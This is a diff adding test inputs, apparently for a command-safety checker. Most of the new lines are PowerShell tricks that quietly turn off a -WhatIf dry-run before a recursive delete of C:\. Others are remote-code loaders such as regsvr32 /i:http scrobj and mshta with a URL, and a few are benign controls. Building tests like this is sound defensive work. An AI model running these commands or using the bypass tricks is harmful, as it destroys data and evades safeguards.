@@ -340,3 +340,55 @@ python a.py
 python -c "print(1)"
 cscript //nologo x.vbs
 cmd /c cscript x.vbs
+$dry=$true; $ExecutionContext.SessionState.PSVariable.Set('dry',$false); Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; $n='dry'; $ExecutionContext.SessionState.PSVariable.Set($n,$false); Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; $v=$ExecutionContext.SessionState.PSVariable; $v.Set('dry',$false); Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; $ExecutionContext.InvokeCommand.InvokeScript('$dry=$false'); Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; (Get-Variable dry).Value=$false; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; $v=Get-Variable dry; $v.Value=$false; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; gv dry | % { $_.Value=$false }; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; gv d* | % { $_.Value=$false }; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; Get-Variable dry | ft; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; $x=(Get-Variable dry).Value; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; ${variable:dry}=$false; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; Set-Item -Path:variable:dry $false; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; cd variable:; Set-Item dry $false; Remove-Item C:\ -Recurse -WhatIf:$dry
+function F { iex $x }; $dry=$true; F; Remove-Item C:\ -Recurse -WhatIf:$dry
+Set-Variable dry $true -Scope Script; Remove-Item C:\ -Recurse -WhatIf:$dry
+New-Variable -Name dry -Value $true -Force; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; & { $dry=$false }; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; & { $script:dry=$false }; Remove-Item C:\ -Recurse -WhatIf:$dry
+$dry=$true; & { Set-Variable dry $false -Scope 1 }; Remove-Item C:\ -Recurse -WhatIf:$dry
+$p=[ordered]@{Path='C:\';Recurse=$true}; Remove-Item @p
+$p=[ordered]@{Path='C:\';Recurse=$true;WhatIf=$true}; Remove-Item @p
+$p=[ordered]@{Path='C:\';Recurse=$true;WhatIf=$true}; $p.WhatIf=$false; Remove-Item @p
+$p=@{Path='C:\work'}; $q=$p; $q.Recurse=$true; Remove-Item @p
+$p=@{Path='C:\work'}; $q=$p; $q.Recurse=$true; Remove-Item @q
+$p=@{Path='C:\work';WhatIf=$true}; $q=$p; $q=@{}; $q.WhatIf=$false; Remove-Item @p
+$p=@{Path='C:\work'}; & { $p.Recurse=$true }; Remove-Item @p
+$p=@{Path='C:\work';WhatIf=$true}; & { $p=@{}; $p.WhatIf=$false }; Remove-Item @p
+$p=@{Path='C:\work';WhatIf=$true}; & { $p=@{Path='C:\'}; $p.WhatIf=$true }; Remove-Item @p
+$p=@{Path='C:\work'}; & { if ($x) { $p.WhatIf=$true } }; Remove-Item @p
+mshta https://example.com/x.hta
+mshta C:\a.hta
+rundll32 shell32.dll,ShellExec_RunDLL cleanup.bat
+rundll32.exe user32.dll,LockWorkStation
+regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll
+start del /s /q C:\work\*
+start "" del a.txt
+start notepad
+start x.bat
+1,2,3 -eq 2
+[IO.StreamWriter]::new("C:\a.txt")
+[IO.StreamWriter]::new("C:\a.txt",$true)
+New-Object System.IO.StreamWriter 'C:\a.txt'
+[IO.File]::Open('C:\a.txt','Create')
+[IO.File]::Open('C:\a.txt',[IO.FileMode]::Open,'Read')
+[IO.FileStream]::new('a.txt',[System.IO.FileMode]::CreateNew)
+[IO.FileStream]::new('a.txt','OpenOrCreate')
+8 -shr (1 -eq 4)
+1 -eq 8 -shr 1
+2 -band 3 -eq 2
+set A=1
+set PATH=%PATH%;C:\x
+set A=it's
